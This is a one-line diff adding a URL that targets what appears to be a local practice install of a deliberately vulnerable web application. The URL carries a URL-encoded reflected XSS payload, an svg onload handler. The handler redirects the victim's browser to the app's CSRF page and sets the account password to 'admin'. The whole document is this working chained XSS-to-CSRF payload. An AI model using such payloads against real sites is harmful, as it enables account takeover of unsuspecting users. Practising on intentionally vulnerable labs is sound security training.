@@ -1,0 +1,1 @@
+http://localhost:4280/vulnerabilities/xss_r/?name=admin%3Csvg%20onload%3D%22window.location.href%3D%27%2Fvulnerabilities%2Fcsrf%2F%3Fpassword_new%3Dadmin%26password_conf%3Dadmin%26Change%3DChange%23%27%22%3E
